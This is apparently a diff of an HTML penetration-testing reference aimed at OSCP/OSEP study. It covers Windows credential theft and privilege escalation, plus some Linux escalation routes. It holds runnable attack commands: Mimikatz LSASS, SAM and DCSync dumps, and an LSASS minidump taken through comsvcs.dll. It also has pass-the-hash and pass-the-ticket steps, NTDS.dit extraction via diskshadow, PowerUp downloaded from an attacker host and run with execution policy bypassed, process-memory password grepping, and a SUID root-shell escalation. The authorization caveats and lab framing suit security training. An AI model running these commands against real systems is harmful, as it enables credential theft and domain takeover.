+<div class="callout"><strong>Interpret the result:</strong> <code>Privilege '20' OK</code> means SeDebugPrivilege was enabled in this process. It does not mean you are SYSTEM, that LSASS is readable, or that domain replication rights exist.</div>
+<h3 id="nav-2-choose-the-credential-source">2 · Choose the credential source</h3>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">2 · Choose the credential source reference table</caption>
+<thead><tr><th>Goal</th><th>Command family</th><th>Actual prerequisite</th></tr></thead>
+<tbody>
+<tr><td>Current logon material in LSASS</td><td><code>sekurlsa::*</code></td><td>Elevated process, SeDebugPrivilege, readable LSASS; PPL/Credential Guard may prevent access</td></tr>
+<tr><td>Local account hashes</td><td><code>lsadump::sam</code></td><td>SYSTEM token for online access, or matching offline SYSTEM and SAM hives</td></tr>
+<tr><td>LSA secrets and service material</td><td><code>lsadump::secrets</code></td><td>SYSTEM-equivalent access or matching offline material</td></tr>
+<tr><td>Domain account replication</td><td><code>lsadump::dcsync</code></td><td>Directory replication rights and network/DNS access to a domain controller</td></tr>
+<tr><td>Current-session Kerberos tickets</td><td><code>kerberos::*</code></td><td>Correct logon session; injecting a ticket does not grant rights the ticket lacks</td></tr>
+<tr><td>DPAPI keys cached in LSASS</td><td><code>sekurlsa::dpapi</code></td><td>Readable LSASS and matching user/system artifacts for the intended blob</td></tr>
+</tbody></table></div>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-3-lsass-material">3 · LSASS material</summary>
+<div class="details-body"><p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-template-risk="unfilled" data-copy-kind="mixed"><code># Remote first (Kali Bash) with admin credentials: lsassy dumps and parses for you
+nxc smb "$TGT" -u "$U" -p "$P" -M lsassy
+
+# On-host (Mimikatz console). Broad view; plaintext may be absent on modern systems
+sekurlsa::logonpasswords
+
+# Narrower outputs are easier to interpret
+sekurlsa::msv                    # NTLM-related MSV material
+sekurlsa::ekeys                  # Kerberos AES/RC4 keys by logon session
+sekurlsa::tickets /export        # all readable LSASS sessions; writes .kirbi files
+sekurlsa::dpapi                  # cached DPAPI master-key material
+
+# No-Mimikatz path: dump LSASS on the target with a LOLBAS, then parse offline on Kali
+tasklist /fi "imagename eq lsass.exe"                                    # get &lt;lsass_PID&gt;
+rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump &lt;lsass_PID&gt; C:\Windows\Temp\lsass.dmp full
+pypykatz lsa minidump lsass.dmp        # on Kali (needs SeDebug/elevated to dump; PPL/Cred Guard may block)
+
+# Correlate Username, Domain, SID, Authentication Id and session type.
+# Do not assume every hash/key belongs to an interactive user.</code></pre></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-4-local-sam-and-lsa-secrets">4 · Local SAM and LSA secrets</summary>
+<div class="details-body"><pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Remote first (Kali Bash) when you hold an admin password or hash:
+nxc smb "$TGT" -u "$U" -p "$P" --sam --lsa
+impacket-secretsdump "$DOMAIN/$U:$P@$TGT"     # fallback
+
+# On-host (Mimikatz console) when you only hold a SYSTEM-capable shell:
+# Check the current process/thread token first
+token::whoami
+
+# If an appropriate SYSTEM token is available to impersonate
+token::elevate
+token::whoami
+lsadump::sam
+lsadump::secrets
+token::revert</code></pre>
+<div class="callout warn"><strong>Token boundary:</strong> <code>token::elevate</code> impersonates a suitable token when one is available; it is not a universal privilege escalation. Revert after the bounded task and re-check the effective identity.</div></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-5-pass-the-hash-and-pass-the-ticket">5 · Pass-the-hash and pass-the-ticket</summary>
+<div class="details-body"><pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Create a process with supplied NTLM material for outbound authentication
+sekurlsa::pth /user:$U /domain:$DOMAIN /ntlm:$NTHASH /run:powershell.exe
+
+# In the spawned Windows process, test one intended resource
+dir \\$TGT\C$
+
+# From Kali, validate the same hash before selecting an execution method
+nxc smb "$TGT" -u "$U" -H "$NTHASH"
+
+# Inspect current-session tickets, inject one KRB_CRED (.kirbi), verify
+kerberos::list
+kerberos::ptt ticket.kirbi
+kerberos::list
+
+# Destructive to the current logon session's Kerberos state; use only deliberately
+kerberos::purge</code></pre>
+<div class="callout warn"><strong>Authentication is not authorization.</strong> A new process or injected ticket proves only that material was loaded. Names, time, SPNs, encryption type, service reachability, account restrictions, and the target ACL still determine whether access works.</div></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-6-dcsync-only-after-proving-replication-rights">6 · DCSync only after proving replication rights</summary>
+<div class="details-body"><pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Confirm the account/edge first; local admin on a member is not enough.
+# Target one necessary account rather than dumping the domain indiscriminately.
+lsadump::dcsync /dc:$DC /domain:$DOMAIN /user:$DOMAIN\krbtgt
+
+# Manual fallback from Kali
+impacket-secretsdump -just-dc-user krbtgt "$DOMAIN/$U:$P@$DC"
+
+# A broad --ntds dump is not equivalent to this targeted request; keep the
+# operation bounded unless the assigned objective actually requires more.</code></pre></div>
+</details>
+<details class="test-drawer command-guide manual-stage-drawer">
+<summary id="nav-failure-router">Failure router</summary>
+<div class="details-body"><div class="table-wrap"><table class="matrix"><caption class="visually-hidden">2 · Choose the credential source reference table</caption>
+<thead><tr><th>Symptom</th><th>Likely meaning</th><th>Next discriminating check</th></tr></thead>
+<tbody>
+<tr><td><code>privilege::debug</code> fails</td><td>Not elevated or SeDebugPrivilege absent/disabled</td><td><code>whoami /groups</code>, <code>whoami /priv</code>, token integrity</td></tr>
+<tr><td>Cannot open LSASS</td><td>PPL, Credential Guard, endpoint protection, or insufficient rights</td><td>Check OS/build and protection state; use SAM/LSA, tickets, DPAPI, or remote/offline paths instead of blindly retrying</td></tr>
+<tr><td>No plaintext password</td><td>Often normal on modern Windows</td><td>Review NTLM, AES keys, tickets, service accounts and DPAPI material</td></tr>
+<tr><td><code>lsadump::sam</code> access denied</td><td>Administrator is not the same as SYSTEM for online SAM access</td><td><code>token::whoami</code>; use an appropriate SYSTEM token or offline hives</td></tr>
+<tr><td>DCSync access denied</td><td>Missing replication rights, wrong domain/DC, or network/DNS failure</td><td>Verify the BloodHound/ACL edge, domain identity, DC name and ports before changing tools</td></tr>
+<tr><td>PTH process starts but service denies</td><td>NTLM rejected, wrong scope, remote restrictions, or insufficient target rights</td><td>Validate the same hash with NetExec against one observed NTLM-capable service</td></tr>
+<tr><td>PTT loads but access fails</td><td>Wrong session, expired ticket, SPN/name/time/encryption mismatch, or no authorization</td><td><code>kerberos::list</code>, <code>klist</code>, DNS/FQDN, clock and exact target service</td></tr>
+</tbody></table></div></div>
+</details>
+<div class="recheck-strip"><strong>After any recovered secret:</strong> label the account, domain, credential type and source; validate it against observed services; then re-enumerate shares, WinRM, RDP, MSSQL, LDAP/BloodHound paths and reachable hosts. Do not spray every recovered value across the range.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-local-checks-powerup">Local checks (PowerUp)</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Penelope menu: run upload_privesc_scripts powerup
+# Fallback:
+iwr -UseBasicParsing "http://${LHOST}/PowerUp.ps1" -OutFile PowerUp.ps1
+powershell -ep bypass -c ". .\PowerUp.ps1; Invoke-AllChecks"
+# unquoted paths, service ACLs, AlwaysInstallElevated, DLL hijacks</code>
+</pre>
+</div></details>
+<details class="block sub operator-card"><summary id="windows-privilege-escalation-sebackup-diskshadow">SeBackup / diskshadow <a class="tag danger" href="tools.html#remediation">⚠ DESTRUCTIVE</a></summary><div class="operator-card-body"><p class="note"><strong>Separate file access from decryption.</strong> Backup semantics can expose encrypted bytes without the key needed for plaintext. DACL denial, locked-file access, VSS creation and encrypted-file key availability are different failures. Reuse existing matching artifacts before another acquisition; <a href="credential-workflows.html#objective-recheck">select the remaining account/key objective</a>.</p>
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Elevated PowerShell; Diskshadow requires Administrators or equivalent rights.
+# SeBackupPrivilege alone does not guarantee permission to create a VSS snapshot.
+# Use an unused Z: and a dedicated writable working directory on a DC.
+@'
+set context persistent nowriters
+add volume c: alias v
+create
+expose %v% z:
+'@ | Set-Content -Encoding ASCII viper.dsh
+diskshadow /s viper.dsh
+robocopy /b Z:\Windows\NTDS . ntds.dit
+reg save HKLM\SYSTEM system
+# Kali, after transferring only the required files:
+impacket-secretsdump -ntds ntds.dit -system system LOCAL
+# Record the created shadow ID; remove only that snapshot/mapping after use.
+# Do not delete all snapshots. A member server does not hold a domain NTDS database.</code>
+</pre>
+</div></details>
+</section>
+<p class="empty hide" id="none">Nothing matches that search.</p>
+</div>
+<details class="recipe-variants" id="sudo-git-diff-pager" data-topic-aliases="sudo git diff git pager shell escape GIT_PAGER sudo -l"><summary>sudo git diff: test the pager and effective identity</summary><div class="variant-body"><p><strong>Entry gate:</strong> <code>sudo -l</code> must permit the relevant Git invocation, and the invoked command must actually open a pager under the elevated context. The exact sudoers command, environment reset and Git configuration control whether this route exists.</p><ol><li>Record the permitted command and run it against a known repository with output long enough to trigger a pager. Inspect the allowed arguments and whether <code>GIT_PAGER</code>, <code>PAGER</code> or Git configuration is accepted.</li><li>Compare a normal read-only diff with the pager process identity. If an interactive pager is reached, use its supported shell escape for a minimal identity check; do not equate a Git invocation with a root shell.</li><li>Capture the effective UID and return to the normal shell; preserve the exact sudoers line and environment for reporting.</li></ol><p><a href="privesc.html#linux-privilege-escalation">Linux delegated-privilege workflow</a>. The local Haystack note identifies this path but does not replace target-specific permission checks.</p></div></details>
+<h2 id="permission-cases" data-topic-aliases="Worked permission cases: the same highlight can fail">Permission cases: confirm the process that uses your change</h2><details class="study-compatibility" data-layout-ui="" data-study-modes="gxpt osep"><summary>Study relevance: GXPT · OSEP</summary><div><ul><li data-study-tag="gxpt"><strong>GXPT P03 · Direct</strong><br>Related baseline material for lateral access and privilege changes; the remaining required depth is: Unfamiliar multi-host cases with explicit identity/route/state handoffs. <a href="study-gxpt.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-penetration-tester-gxpt">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="osep"><strong>OSEP O10 · Supporting</strong><br>Related baseline material for Linux post-access; the remaining required depth is: Dedicated loader/library/consumer-context tasks and failure/restore evidence. <a href="study-osep.html#objective-map">Route status</a> · <a href="https://www.offsec.com/documentation/PEN300-Syllabus.pdf">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details><p>Privilege paths need a consumer, control and trigger. These examples show how to complete the existing manual fallback rather than choosing an exploit from a color.</p>
+<p class="note"><strong>Worked cases at a glance — the five fields.</strong> Each row is the full loop a highlight must complete: the privileged <em>consumer</em>, the <em>right</em> you must already hold, the <em>trigger</em> that runs your input, the <em>identity</em> you become, and the <em>failed-control</em> — the negative test that says the path is a dead end, so you record it and move on rather than forcing it. Illustrative recognition patterns, not executed against any target; each links to the commands above that turn it into action.</p>
+<div class="table-wrap"><table><thead><tr><th scope="col">Case</th><th scope="col">Consumer</th><th scope="col">Required right</th><th scope="col">Trigger</th><th scope="col">Resulting identity</th><th scope="col">Failed-control — move on when…</th></tr></thead><tbody>
+<tr><td><a href="#nav-2-privileged-consumers-and-recurring-execution">Linux scheduled script</a></td><td>A root cron entry or systemd timer whose command is a script file.</td><td>Write on the script <em>or</em> its parent directory (step-3 writable find). Reading it is not enough.</td><td>The schedule; note the interval and wait rather than re-triggering blindly.</td><td>root — confirm, don't assume: have the job write <code>id</code> to a path you can read, then read it.</td><td>The timer runs a different path (e.g. <code>backup.safe</code>), or the unit sets a non-root <code>User=</code>.</td></tr>
+<tr><td><a href="#linux-privilege-escalation-sudo-abuse-beyond-gtfobins">Linux sudo rule</a></td><td>The program your <code>sudo -l</code> rule runs as another user.</td><td>The exact RunAs plus command/arguments the rule allows.</td><td>You invoke the permitted command.</td><td>The RunAs user (root only if the rule allows it) — verify with <code>id</code>.</td><td><code>secure_path</code>/NOEXEC or a fixed non-interactive command removes the shell/file primitive.</td></tr>
+<tr><td><a href="#unknown-suid-workflow">Linux SUID binary</a></td><td>A root-owned binary with the SUID bit that exposes a file read/write/exec function.</td><td>Execute on the binary, plus a function that matches your goal.</td><td>You run it.</td><td>Effective UID 0 — verify with <code>id</code> <em>before</em> using the shell form.</td><td>It drops privileges, or no read/write/exec function fits the observed binary and version.</td></tr>
+<tr><td><a href="#windows-privilege-escalation-service-and-installer-abuse">Windows service</a></td><td>A service running as SYSTEM or a service account.</td><td>Write on the binary, its directory, or <code>SERVICE_CHANGE_CONFIG</code> (check <code>sc qc</code>/<code>sdshow</code>).</td><td>A service restart you can actually cause.</td><td>The service account (often SYSTEM) — verify the resulting token.</td><td>The binary path is quoted and not writable, or you cannot restart/reload the service.</td></tr>
+<tr><td><a href="#windows-privilege-escalation-scheduled-tasks">Windows task / DLL</a></td><td>A scheduled-task action, or a DLL a privileged process loads.</td><td>Write on the action/dependency, or on an earlier directory in the DLL search path.</td><td>The schedule/logon, or the process's load event.</td><td>The task's run-as account, or the loading process's identity.</td><td>The action path is not writable, or the DLL resolves from a protected path first.</td></tr>
+<tr><td><a href="#windows-privilege-escalation-token-privileges">Windows SeImpersonate</a></td><td>A privileged client you can coerce to connect to your named pipe.</td><td><code>SeImpersonatePrivilege</code> enabled in your token (<code>whoami /priv</code>).</td><td>The coercion/RPC call the chosen implementation triggers.</td><td>SYSTEM — verify the resulting token, don't assume.</td><td>The privilege is absent, or the implementation's required COM/RPC/service state is missing.</td></tr>
+</tbody></table></div>
+<ol class="workflow-steps"><li>Linux scheduled-script case: id, namei/getfacl and timer evidence identify analyst, /opt/jobs/backup.sh, and the root-run consumer. Preserve script bytes/mode/owner and every changed field.</li><li>After confirming permitted control and an observed trigger, use a unique identity marker in a disposable lab copy/path; verify the marker’s contents and owner after the next full cycle. A readable marker alone may be pre-existing: compare a negative/control run.</li><li>Linux sudo case: inspect the exact RunAs/arguments and installed program behavior. A pager shell feature differs from a fixed noninteractive command; secure/NOEXEC/environment constraints can block the presumed primitive.</li><li>Windows service case: record qc/sdshow, executable and parent ACL, service account and start/stop/reload trigger. Changing a file is not effective if the process consumes another path or cannot reload.</li><li>Windows DLL/task case: prove the observed load/task action and runtime identity, exact search path, writable location and trigger. A missing DLL name or scheduled task list is not enough.</li><li>Restore the changed delta and compare bytes/config, permissions and original runtime state. Start a fresh identity check rather than assuming a cached token changed.</li></ol><p class="command-context">Target Linux · Bash · baseline inspection only; UNIT is the observed timer/service</p><pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>id
+namei -l /opt/jobs/backup.sh
+getfacl /opt/jobs/backup.sh
+sha256sum /opt/jobs/backup.sh
+systemctl list-timers --all
+# Read the specific observed unit, if allowed:
+systemctl cat "$UNIT"</code></pre><figure class="output-example"><figcaption>Illustrative output · layout varies by version · not a captured lab result</figcaption><pre data-reference-output=""><code>Case A: root consumer + writable consumed script + observed next trigger → candidate verified with marker.
+Case B: writable script, but timer executes /opt/jobs/backup.safe → no demonstrated execution from this write.</code></pre><p>The changed consumed input is the discriminating fact. Token/UID checks establish the resulting context; the script name and highlight do not.</p></figure><div class="callout"><strong>Failure routing:</strong> Consumer absent → trace dependencies; write denied/mask blocks → another primitive; trigger missing → observation; marker wrong user → process context; process reload denied → service/task rights.</div><p><strong>Evidence and closure:</strong> Attach before/after identity and trigger evidence; remove marker and restore the exact changed input.</p><p class="chain-link"><a href="output.html#linux-permissions">Linux decoding</a> · <a href="output.html#windows-rights">Windows decoding</a> · <a href="chains.html#file-write-consumer">Consumer chain</a></p>
+<details class="page-information" data-layout-ui=""><summary>Page information &amp; tool review</summary><div class="page-help-body"><div class="maturity-banner" role="note" data-maturity="REFERENCE" aria-label="Page maturity: REFERENCE. Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target." style="margin:.4rem 0 1.1rem;display:flex;gap:.5rem;align-items:baseline;flex-wrap:wrap"><span class="study-badge">Maturity: REFERENCE</span><span class="maturity-basis" style="font-size:.8rem;color:var(--dim)">Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target.</span></div>
+</div></details><div class="foot">Operational reference. Verify installed-tool flags with <code>--help</code> and re-check current exam rules before use.</div>
+<h2 id="gcore-credential-workflow">Process memory: gcore → minimal credential validation</h2><p class="note">First inspect <a href="credential-workflows.html#saved-process-artifacts">saved dumps and profiles</a>. A Windows application-process source uses the same named-material/owner/coverage decision; it is distinct from LSASS.</p>
+<p>First identify the process, owner and command line. A permission to execute <code>gcore</code> or attach a debugger is a prerequisite; it is not permission to dump unrelated processes. Confirm the exact sudo rule and PID instead of dumping every process.</p>
+<p class="command-context">Linux target · Bash · authorized process only</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>ps -eo pid,user,args
+sudo -n -l
+PID='REPLACE_WITH_CONFIRMED_PID'
+umask 077
+mkdir -p "$HOME/core-review"
+# Only where the measured sudo rule permits gcore for this process:
+sudo gcore -o "$HOME/core-review/core" "$PID"
+# Confirm output ownership and restrict access before reading.
+ls -l "$HOME/core-review/core.$PID"
+# If root owns the dump, use only a separately permitted read route; do not assume access.
+strings "$HOME/core-review/core.$PID" | grep -i -m 10 -E 'pass(word|wd)?|credential|secret'</code></pre>
+<p>Debugging can briefly pause the process and produce a large sensitive file. A negative string search does not prove no secrets exist. Extract the smallest candidate, confirm its intended account and service, and perform one bounded credential validation. Record the causal handoff and delete only your dump after evidence is retained securely. <a href="https://sourceware.org/gdb/current/onlinedocs/gdb.html/Core-File-Generation.html">GDB core generation</a>.</p>
+
+<h2 id="unknown-suid-workflow">Unknown or renamed SUID binary → measured effective UID</h2><p class="note">Inspect <a href="output.html#process-context-failure">full identity, inherited restrictions and tracing</a>. An effective UID change is not a complete login/group transition.</p>
+<p>A filename is not a capability. Inspect ownership, mode, architecture, strings and help before choosing a function. Use <code>file</code>, <code>stat</code> and <code>readelf</code>; compare the behavior with the actual upstream program. Do not treat a renamed executable as a new exploit.</p>
+<p class="command-context">Linux target · Bash · inspect observed file</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>BIN='REPLACE_WITH_OBSERVED_ABSOLUTE_PATH'
+stat "$BIN"
+file "$BIN"
+readelf -h "$BIN"
+strings "$BIN" | head -n 40
+# If confirmed as start-stop-daemon, owned by root with SUID set:
+# Check installed help and use its direct exec capability to measure identity first.
+"$BIN" -S -x /usr/bin/id
+# Only after effective UID is verified, the documented SUID shell form is:
+"$BIN" -S -x /bin/sh -- -p</code></pre>
+<p>The shell's privilege handling and installed version matter. For gdb, dosbox, hping3, PHP, wget or knife, select the documented function that matches the observed SUID/sudo/capability context; shell, file read and file write are different outcomes. Preserve <code>id</code> evidence and stop when the prerequisite fails. Source: <a href="https://gtfobins.org/gtfobins/start-stop-daemon/">GTFOBins start-stop-daemon</a>.</p>
+
+<h2 id="runtime-library-workflow">Runtime shared-object lookup → privileged consumer</h2><p class="note">Resolve the <a href="script-workflows.html#runtime-contract">actual executable/interpreter, launch directory, cache/library consumer and parent rights</a>. A writable dependency alone does not establish consumption.</p>
+<p>Connect the missing or writable library to the process that loads it. Static dependencies, <code>dlopen()</code> paths and launch context can differ. A writable directory alone is insufficient: prove the path is searched, the file is consumed, and the consumer has the required effective identity.</p>
+<p class="command-context">Linux target · Bash · static inspection first</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>BIN='REPLACE_WITH_OBSERVED_EXECUTABLE'
+file "$BIN"
+readelf -d "$BIN" | grep -E 'NEEDED|RPATH|RUNPATH'
+stat "$BIN"
+# On your owned, nonprivileged fixture/copy, observe file lookup:
+strace -f -e trace=file "$BIN"
+# Compare launch CWD, resolved dependency paths and directory permissions.
+# Do not use ldd on an untrusted executable; it can execute code.</code></pre>
+<p>Tracing a SUID program may suppress privilege transitions or be denied; that result does not establish the privileged launch's behavior. Secure execution commonly strips <code>LD_PRELOAD</code>/<code>LD_LIBRARY_PATH</code>. Validate with a controlled marker library in an authorized lab only after proving the privileged consumer independently. Record the original artifact, ABI, trigger, marker identity and restoration. <a href="https://manpages.debian.org/testing/manpages/ld.so.8.en.html">ld.so search order and secure execution</a> · <a href="enumeration.html#nav-linux-dependency-tracing">dependency tracing</a>.</p>
+<section class="block" data-sec="extended techniques" id="extended-techniques"><h2 id="nav-extended-techniques">Extended Windows & Linux technique notes</h2><p class="note">Transferable techniques distilled from public write-ups, named by method and mapped to PEN-200 where relevant. Each links its source writeup as a reference; examples are read-only and for authorized testing only.</p><section class="tech-card" id="follina-msdt-protocol-handler-cve-2022-30190"><h3>Follina / MSDT protocol handler (CVE-2022-30190)</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 07.2: Office">07.2</span> <span class="tag info" title="PEN-200 08.1: Public exploits · Review">08.1</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> Suspicious Office/HTML content containing ms-msdt or remote template/protocol-handler references; historical Windows build.</p><p><strong>Workflow:</strong> Correlate document metadata with Windows build and patch status. Investigate the HTML or document relationship: a URL may cause protocol invocation without macros. In an isolated snapshot, verify handler presence and capture the resulting process chain rather than assuming any URL produces execution.</p><p><strong>Verify:</strong> Observe parent-child processes (Office, browser, msdt), URL access, and vendor patch level; compare with benign control document.</p><p><strong>Caveat:</strong> Legacy vulnerability. Modern patched hosts and policy mitigations differ. Do not infer exploitability from an ms-msdt string alone.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>file suspect.docx
+unzip -l suspect.docx | head -40
+strings suspect.html | grep -Ei "ms-msdt|msdt.exe|http"</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2022/12/10/htb-outdated.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="wsus-sharpwsus-trust-boundary"><h3>WSUS / SharpWSUS trust boundary</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 12.2: Services">12.2</span> <span class="tag info" title="PEN-200 17.2: Permissions">17.2</span> <span class="tag advanced" title="Study alignment only; does not indicate exam permission">Beyond OSCP core</span></div><p><strong>Look for:</strong> TCP 8530/8531, WsusContent / UpdateServicesPackages SMB shares, WSUS Administrators membership.</p><p><strong>Workflow:</strong> Record WSUS server URLs, client targeting groups, update-signing posture and who can approve or publish updates. In a disposable AD lab, distinguish server enumeration, update staging, target group approval and verification that a client fetched an approved update. Track rollback and removal of test updates.</p><p><strong>Verify:</strong> Correlate update approval, client log, signature trust and originating server; verify no production device was touched.</p><p><strong>Caveat:</strong> Merely being in WSUS Administrators is not sufficient for every attack; client trust/configuration, signing and approval gates must all align.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate" -ErrorAction SilentlyContinue
+whoami /groups | findstr /i WSUS</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2022/12/10/htb-outdated.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+
+<section class="tech-card" id="windows-dll-and-appdomainmanager-loading-paths"><h3>Windows DLL and AppDomainManager loading paths</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 12.2: Services">12.2</span> <span class="tag info" title="PEN-200 07.1: Client-side · Recon">07.1</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> Writable application/service directory, .NET executable/config, scheduled service runs as privileged identity.</p><p><strong>Workflow:</strong> Enumerate service ImagePath, working directory, ACL inheritance and DLL/.NET assembly resolution. For managed services, inspect supported AppDomainManager configuration and which assembly is selected. Test with an inert marker DLL in a disposable VM before making claims about privileged execution.</p><p><strong>Verify:</strong> Confirm load event and execution identity through ProcMon/Sysmon; revert service and configuration changes.</p><p><strong>Caveat:</strong> AppLocker/WDAC, constrained language mode and .NET runtime version affect feasibility; a writable folder alone is not proof.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>Get-CimInstance Win32_Service | Select-Object Name,StartName,PathName
+Get-Acl "C:\Path\To\Service" | Format-List</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/10/17/htb-eloquia.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="windows-certificate-and-document-triage"><h3>Windows certificate and document triage</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 07.2: Office">07.2</span> <span class="tag info" title="PEN-200 11.3: Hashes">11.3</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> SMB share contains ZIP, PFX, document, saved connection profile or recent PowerShell history.</p><p><strong>Workflow:</strong> Preserve original; identify file type; inspect PKCS#12 certificate metadata and ZIP entries; test certificate-based authentication in a lab after validating issuer, EKU and account mapping. Examine console history for secrets only under explicit scope.</p><p><strong>Verify:</strong> Correlate WinRM TLS port, certificate thumbprint, key availability and authenticated principal.</p><p><strong>Caveat:</strong> Do not upload private keys/certificates to public cracking services. Source command availability differs by OpenSSL version.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>file artifact.pfx
+openssl pkcs12 -in artifact.pfx -info -noout
+unzip -l collected.zip</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2022/08/20/htb-timelapse.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2022/12/10/htb-outdated.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="python-pth-module-shadowing-pyc-import-hijack"><h3>Python .pth / module shadowing / pyc import hijack</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.3: Files">13.3</span> <span class="tag info" title="PEN-200 13.4: Components">13.4</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> Privileged Python process adds user-writable directories to sys.path, runs stale pycache, or imports by name.</p><p><strong>Workflow:</strong> Inspect full interpreter environment: sys.path, site package processing, import order, compiled bytecode and permission boundaries. Reproduce with a harmless marker module and remove it. Check whether -S, isolated mode or venv changes imports.</p><p><strong>Verify:</strong> Prove effective import path and UID, and whether changed import runs after process restart.</p><p><strong>Caveat:</strong> Python .pth is processed during site initialization in appropriate directories; not every writable path processes it.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>python3 -S -c "import sys; print(sys.path)"
+python3 -c "import site,sys; print(site.getsitepackages()); print(sys.path)"</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/09/26/htb-smarthire.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2026/03/28/htb-browsed.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2026/03/21/htb-conversor.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
+<section class="tech-card" id="needrestart-sudo-environment-boundaries"><h3>needrestart / sudo / environment boundaries</h3><div class="tech-tags" aria-label="PEN-200 crosswalk alignment"><span class="tag info" title="PEN-200 13.2: Trails">13.2</span> <span class="tag info" title="PEN-200 13.4: Components">13.4</span> <span class="tag info" title="Study alignment only; does not indicate exam permission">OSCP supporting</span></div><p><strong>Look for:</strong> Privileged needrestart scans processes, predictable PYTHONPATH or writable config, sudo version and defaults.</p><p><strong>Workflow:</strong> Record package version, sudo policy, process environment, path ownership and restart/reload behavior. Test in a throwaway OS image with synthetic modules and compare patched behavior. Identify whether automatic restarts actually occur.</p><p><strong>Verify:</strong> Capture package version and timestamped logs, check patched package changelog.</p><p><strong>Caveat:</strong> CVE-2024-48990 and adjacent flaws depend on precise version/configuration; do not equate sudo permission with exploitability.</p><div class="tech-cmd-head">Read-only / diagnostic example — adapt to your lab and installed version</div><pre><code>dpkg-query -W needrestart sudo 2&gt;/dev/null || true
+sudo -l</code></pre><p class="tech-sources"><strong>Reference:</strong> <a href="https://0xdf.gitlab.io/2026/03/21/htb-conversor.html" rel="noopener noreferrer" target="_blank">writeup</a> · <a href="https://0xdf.gitlab.io/2026/03/07/htb-expressway.html" rel="noopener noreferrer" target="_blank">writeup</a></p></section>
